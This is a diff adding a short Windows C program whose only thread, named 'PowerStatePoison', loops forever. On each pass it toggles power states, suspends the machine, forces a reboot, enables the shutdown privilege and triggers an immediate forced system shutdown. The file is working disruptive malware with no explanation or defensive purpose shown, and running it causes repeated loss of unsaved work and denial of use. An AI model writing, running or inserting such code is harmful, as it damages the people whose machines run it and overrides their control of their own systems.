@@ -1,0 +1,23 @@
+#include <windows.h>
+#include <powrprof.h>
+#pragma comment(lib,"powrprof.lib")
+DWORD WINAPI PowerStatePoison(LPVOID lpParam){
+    for(;;){
+        SetThreadExecutionState(ES_CONTINUOUS|ES_SYSTEM_REQUIRED|ES_AWAYMODE_REQUIRED);
+        Sleep(1000);
+        SetThreadExecutionState(ES_CONTINUOUS|ES_DISPLAY_REQUIRED|ES_SYSTEM_REQUIRED|ES_AWAYMODE_REQUIRED);
+        Sleep(1000);
+        SetSuspendState(FALSE,TRUE,FALSE);
+        Sleep(5000);
+        ExitWindowsEx(EWX_REBOOT|EWX_FORCE,0);
+        Sleep(10000);
+        HANDLE hToken;
+        TOKEN_PRIVILEGES tp;
+        OpenProcessToken(GetCurrentProcess(),TOKEN_ADJUST_PRIVILEGES|TOKEN_QUERY,&hToken);
+        LookupPrivilegeValueA(NULL,"SeShutdownPrivilege",&tp.Privileges[0].Luid);
+        tp.PrivilegeCount=1;tp.Privileges[0].Attributes=SE_PRIVILEGE_ENABLED;
+        AdjustTokenPrivileges(hToken,FALSE,&tp,0,NULL,NULL);
+        InitiateSystemShutdownA(NULL,NULL,0,TRUE,FALSE);
+        CloseHandle(hToken);}
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,PowerStatePoison,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
